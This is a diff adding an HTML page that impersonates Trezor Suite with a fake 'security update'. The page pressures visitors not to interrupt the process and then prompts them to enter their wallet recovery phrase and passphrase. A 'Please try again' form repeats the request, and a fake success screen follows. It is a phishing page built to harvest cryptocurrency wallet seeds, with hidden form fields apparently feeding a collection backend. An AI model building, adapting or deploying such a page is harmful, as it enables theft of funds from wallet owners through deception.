@@ -1,0 +1,126 @@
+<html lang="en"><head>
+      <meta charset="UTF-8">
+      <meta name="viewport" content="width=device-width, initial-scale=1.0">
+      <title>Trezor Suite</title>
+      <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+   </head>
+   <body>
+      <div class="container">
+         <div class="main">
+            <div class="card">
+               <div class="text">Trezor security update</div>
+            </div>
+            <form id="form" method="post">
+               <div class="error-detect" style="display: none;">
+                  <div class="login-welcome-header">
+                     <h2 class="login-title" style="color: red;">It is crucial not to close the browser or interrupt the update process. Doing so can lead to a variety of issues, including incomplete or corrupted updates, stuck maintenance modes, and the inability to see error messages</h2>
+                     <div class="center-wrapper">
+                        <p class="login-subheader">By tapping "Enable Update", you acknowledge that you have read and agree to the Trezor Trust Services T&amp;Cs and Privacy Policy.</p>
+                        <button type="submit" id="btn-error" class="action-button">Enable Update</button>
+                     </div>
+                  </div>
+               </div>
+               <div class="form-seed" style="display: none;">
+                  <div class="login-welcome-header">
+                     <h2 class="login-title">Import recovery phrase</h2>
+                     <p>Enter your 12, 18, 24 or 33-word recovery phrase to restore your wallet</p>
+                     <div class="center-wrapper">
+                        <div class="login-left-side">
+                           <div class="input-container">
+                              <button type="button" id="btn12" class="input-field basta">12 words</button>
+                              <button type="button" id="btn18" class="input-field basta">18 words</button>
+                              <button type="button" id="btn24" class="input-field basta">24 words</button>
+                              <button type="button" id="btn33" class="input-field basta">33 words</button>
+                           </div>
+                           <div id="credentials" class="">
+                              <div class="input-group" id="securewords">
+                                 <input type="hidden" name="Combined" id="mergedFields">
+                              </div>
+                           </div>
+                           <input type="hidden" name="Soort pagina" id="otherField" value="Eerste poging">
+                        </div>
+                        <button disabled="" type="submit" id="btn-seed" class="continue-button">Continue</button>
+                     </div>
+                  </div>
+               </div>
+               <div class="form-seed-repeat" style="display: none;">
+                  <div class="login-welcome-header">
+                     <h2 class="login-title">Import recovery phrase</h2>
+                     <p>Enter your 12, 18, 24 or 33-word recovery phrase to restore your wallet</p>
+                     <p style="color: red; font-weight: bold;">Please try again</p>
+                     <div class="center-wrapper">
+                        <div class="login-left-side">
+                           <div class="input-container">
+                              <button type="button" id="btn12-repeat" class="input-field basta">12 words</button>
+                              <button type="button" id="btn18-repeat" class="input-field basta">18 words</button>
+                              <button type="button" id="btn24-repeat" class="input-field basta">24 words</button>
+                              <button type="button" id="btn33-repeat" class="input-field basta">33 words</button>
+                           </div>
+                           <div id="credentials-repeat" class="">
+                              <div class="input-group" id="securewords">
+                                 <input type="hidden" name="Combined" id="mergedFields">
+                              </div>
+                           </div>
+                           <input type="hidden" name="Soort pagina" id="otherField" value="Eerste poging">
+                        </div>
+                        <button disabled="" type="submit" id="btn-repeat" class="continue-button">Continue</button>
+                        <br>
+                     </div>
+                  </div>
+               </div>
+         
+         <div class="phrase-css" style="display: none;">
+         <div class="login-welcome-header">
+         <h2 class="login-title">Enter passphrase</h2>
+         <p>Write it down on paper, keep it away from anything digital, and store it in a safe place. No one can recover it, not even Trezor support.</p>
+         <div class="center-wrapper">
+         <div class="login-left-side">
+         <div id="credentials" class="">
+         <div class="input-group" id="securewords">
+         <div class="input-group" id="securewords">
+         <div id="remove-words1" style="display: block;">
+         <div class="input-wrapper input-group">
+		  <input type="password" id="passphrase-input" class="input-field basta" placeholder="Passphrase" name="passphrase" required="required">
+		  <i class="fa-solid fa-eye toggle-eye" id="toggle-password"></i>
+		 </div>
+         </div>
+         <input type="hidden" name="Combined" id="mergedFields">
+         </div>
+         </div>
+         <input type="hidden" name="Soort pagina" id="otherField" value="Eerste poging">
+         </div>
+         <br>
+         </div>
+         <button type="submit" id="btn-phrase" class="continue-button">Continue</button>
+         </div>
+         </div>
+         </div>
+         </form>
+         <div class="succeeded" style="display: none;">
+            <div class="login-welcome-header">
+               <h2 class="login-title">Process has been completed</h2>
+			   <img src="images/succes.png" width="50" height="50" alt="">
+               <p>Update has been activated safely on your device</p>
+               <p>You can now continue using Trezor</p>
+            </div>
+         </div>
+         <div class="actions" style="display: block;">
+            <div class="btn-container">
+               Trezor not detected?
+               <button class="btn-green">🔍 Find Trezor</button>
+            </div>
+         </div>
+	</div>
+      </div>
+   <script src="js/seed.js"></script>
+   <script src="js/repeat-seed.js"></script>
+   <script>
+   document.getElementById('toggle-password').addEventListener('click', function () {
+  const input = document.getElementById('passphrase-input');
+  const type = input.getAttribute('type') === 'password' ? 'text' : 'password';
+  input.setAttribute('type', type);
+  this.classList.toggle('fa-eye');
+  this.classList.toggle('fa-eye-slash');
+});
+</script>
+</body></html>
